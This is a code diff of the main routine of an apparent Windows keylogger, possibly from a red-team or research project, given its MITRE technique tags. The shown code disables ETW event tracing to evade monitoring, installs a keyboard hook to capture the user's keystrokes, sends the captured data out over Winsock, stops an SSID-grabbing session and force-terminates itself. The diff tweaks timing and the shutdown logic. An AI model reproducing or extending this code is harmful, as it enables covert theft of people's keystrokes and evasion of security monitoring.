@@ -101,7 +101,6 @@ int main() {
 
 	// Modifying ETW
 	disableETW();
-	OutputDebugStringW(L"[KD - HARMDS] ETW has been tampered with (T1055.001, T1685)");
 
 	// Keylog Time - grabs user's keyboard input
 	BufferedSender sender(1024, 50000);
@@ -115,7 +114,7 @@ int main() {
 	keyThread = std::thread(InstallHook);
 
 	// Wait
-	Sleep(100000);
+	Sleep(200500);
 	SendWinsockData("Exfil sequence completed!\n");
 	sender.StopAutoFlush();
 	sender.FlushRemaining();
@@ -128,14 +127,17 @@ int main() {
 	///////////////////////
 
 	// Shutdown sequence
-	if (etwThread.joinable()) { etwThread.join(); }
-	if (keyThread.joinable()) { keyThread.join(); }
-	OutputDebugStringW(L"[KD - HARMDS] Threads joined\n");
 	StopEtwSession();
 	OutputDebugStringW(L"[KD - HARMDS] Stoped SSID grab\n");
 	CloseHandle(hMutex);
 	OutputDebugStringW(L"[KD - HARMDS] Closing application mutex\n");
 	OutputDebugStringW(L"[KD - HARMDS] Program is terminating\n");
+	TerminateProcess(GetCurrentProcess(), 0);
+	// No work. Threads hangs
+	// if (etwThread.joinable()) { etwThread.detach(); }
+	// if (keyThread.joinable()) { keyThread.join(); }
+
+	// redundant
 	return 0;
 }
 
